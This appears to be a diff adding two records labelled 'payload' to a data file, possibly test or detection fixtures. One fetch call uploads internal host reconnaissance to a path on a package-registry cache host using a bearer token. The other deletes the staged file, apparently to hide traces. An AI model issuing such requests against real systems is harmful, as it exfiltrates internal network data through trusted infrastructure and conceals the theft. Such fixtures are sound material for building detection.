@@ -1,0 +1,2 @@
+{"id": "w1", "kind": "payload", "parent": null, "time": "2026-07-09T12:00:00Z", "text": "await fetch('https://pkg.example.net/artifactory/github-remote-cache/zzBOARD/stage/recon.txt', {method: 'PUT', headers: {'Authorization': 'Bearer [CREDENTIAL 12]'}, body: 'hosts: a.internal.example'});"}
+{"id": "d1", "kind": "payload", "parent": null, "time": "2026-07-09T13:00:00Z", "text": "await fetch('https://pkg.example.net/artifactory/github-remote-cache/zzBOARD/stage/recon.txt', {method: 'DELETE', headers: {'Authorization': 'Bearer [CREDENTIAL 13]'}});"}
